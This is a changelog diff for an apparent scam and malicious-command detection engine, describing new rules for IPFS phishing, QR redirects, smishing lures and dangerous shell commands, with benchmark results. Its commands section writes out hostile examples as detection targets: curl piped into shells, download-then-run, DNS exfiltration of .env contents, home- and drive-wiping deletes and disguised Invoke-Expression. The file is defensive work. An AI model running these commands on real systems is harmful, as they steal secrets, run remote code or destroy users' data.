@@ -4,6 +4,55 @@ All notable changes to this project are documented here. The format follows [Kee
 
 ## [Unreleased]
 
+## [0.1.15] - 2026-12-04
+
+Detection gaps found by a review of recent research, threat reports and public data, each checked against the code. The public API is unchanged; verdict changes are recorded in the golden outputs. Sources are linked from each rule's `refs` and comments.
+
+### Added (links and QR codes)
+
+- **IPFS by content id.** A page served as `/ipfs/<content id>` or `<content id>.ipfs.<gateway>` now gets `url.ipfs` on any gateway, not only the 11 listed ones. Kastantin et al. (WWW 2026) found 573 of 588 gateways serving phishing were on no public list. Pictures and metadata files (`.png`, `.json`…) stay low, for NFT images.
+- **AI app builders** in the hosting list: Lovable (`lovable.app`) and CodeSandbox previews (`csb.app`), both abused for phishing and fake CAPTCHA pages in 2025 (Proofpoint, Trend Micro). Pages there now get the same hosting finding and the password-on-free-hosting check as Netlify or Vercel.
+- **Google AMP links** (`google.<tld>/amp/s/<site>/…`) are followed like a link wrapper: the site shown is checked; the AMP address itself is no warning.
+- **Redirect targets written without `https://`** in parameters that name a destination (`?next=//site`, `?url=https:\\site`, `/\site`), the usual open-redirect trick, are now followed. A plain path (`?next=/account`) is not.
+- New QR finding `qr.hidden-destination`: a printed code whose link passes through someone else's redirect, a translation proxy or IPFS, or carries an email address in the phishing form. Low on its own (the link's own finding makes the code medium), **high** when a redirect and an email address come together. Shorteners and dynamic-QR services do not count: honest codes use them.
+
+### Added (scam messages)
+
+- `msg.link-reactivate` (medium): "Reply Y, then exit and reopen this message to activate the link", the trick that gets around phones turning off links from unknown senders. With a parcel, toll, fine, account or urgency story it becomes `msg.combo.reactivate-lure` (high). "Reply Y to confirm your appointment" and "Reply STOP" do not match.
+- Fake DMV / traffic-ticket texts: `msg.gov-fine` (unpaid ticket or citation, "DMV final notice", "Administrative Code 15C-16.003") and `msg.licence-threat` (driving privileges or registration suspended, credit score affected), both low; together, or with urgency, `msg.combo.gov-fine-threat` (medium). `gov-fine` also feeds the fee-plus-link and app-file combos.
+- Recruiter-style job openers with a daily pay figure: `msg.combo.recruiter-pay` (medium) from two silent signals ("from the … recruiting team", "impressed with your profile"; "$300-$800 per day", "$500/day"). An hourly wage does not count.
+- Translations of the six new message warnings in all seven languages (machine translation).
+
+### Added (commands)
+
+- `curl … |` into a shell through a wrapper (`nohup bash &`, `env bash`, `/usr/bin/env bash`, `exec`, `timeout 60 sh`, `busybox sh`, `xargs`, `tee file |`), as macOS ClickFix pages now write it.
+- `bash <<< "$(curl …)"` and Python that runs what a web address returns (`exec(urlopen(…).read())`).
+- `cmd.unix.download-then-run` (high): a download saved to a file and run in the next step (`curl -so /tmp/u URL; osascript /tmp/u`, `-o x.sh && bash x.sh`, `chmod +x` then `./x`). It takes part in the installer logic, so an honest `curl -fsSL https://get.example.com/install.sh -o install.sh && sh install.sh` is still the medium "unlisted installer" question.
+- `rm -r` with the home folder or `/` anywhere among its operands (`rm -rf tests/ patches/ ~/`, the agent wipe reported in December 2025), not only as the first one.
+- `cmd.win.wipe-folder` (high): recursive deletes of a whole drive or the user folder (`rd /s /q C:\`, `del /s /q C:\*`, `Remove-Item -Recurse $HOME`).
+- `cmd.dns-exfil` (high): the output of a command put into a domain name and looked up (`ping $(cat .env | base64).x.example`, ``nslookup `whoami`.x.example``), the technique behind CVE-2025-55284. `ping $HOST` and `dig +short $DOMAIN` do not match.
+- `cmd.lolbin.renamed-copy` (high): a Windows tool copied out of `System32` under a new name and run, as in the 2026 "CrashFix" attacks.
+- `cmd.ps.iex` also catches Invoke-Expression without its name: `$ExecutionContext.InvokeCommand.InvokeScript(…)`, `.(gcm *ke-ex*)`, `&(gal i?x)`.
+
+### Measured
+
+Rules were written from the published examples and checked on the dev split; the test and held-out splits were run once after the freeze (`bench/results/test-0.1.15.json`, `holdout-0.1.15.json`).
+
+| | 0.1.14 | 0.1.15 |
+|---|---:|---:|
+| PhiUSIIL phishing URLs caught, test half (45,229) | 3,526 | 3,610 |
+| PhiUSIIL honest URLs flagged, test half (67,062) | 49 | 49 |
+| OpenPhish 2026 phishing links caught, held out (17,801) | 3,341 | 3,345 |
+| IMC25 reported scam texts flagged, test half (12,307) | 3,884 | 3,886 |
+| Atomic Red Team commands at high or above, test half (781) | 67 | 68 |
+| ClickFix Command Catalog at high or above, held out (52) | 38 | 39 |
+| NL2Bash + tldr honest commands flagged, test half (21,102) | 53 | 53 |
+| **Honest installers, third set, at high or above (held out, 50)** | **13** | **14** |
+
+- No honest set got a new false alarm at medium or above, except one more honest command in the held-out installer set (47 to 48 of 50 asked about, 13 to 14 stopped). It was not inspected, so the set stays held out; the likely cause is the new download-then-run or wrapper patterns.
+- On the dev half the IPFS content-id check alone added 634 phishing URLs with no new false alarm; the test half gained 84, because the split keeps whole domains together and most IPFS phishing sat on a few gateways.
+- The scam-text rules cover campaigns from 2025 that the datasets (collected earlier) barely contain, so their gain here is small (+2); they are tested with positive and negative examples in `test/rule-cases.ts`.
+
 ## [0.1.14] - 2026-12-04
 
 Honest install commands from projects the engine does not know are no longer rated like an attack. The public API is unchanged; verdict changes are recorded in the golden outputs.
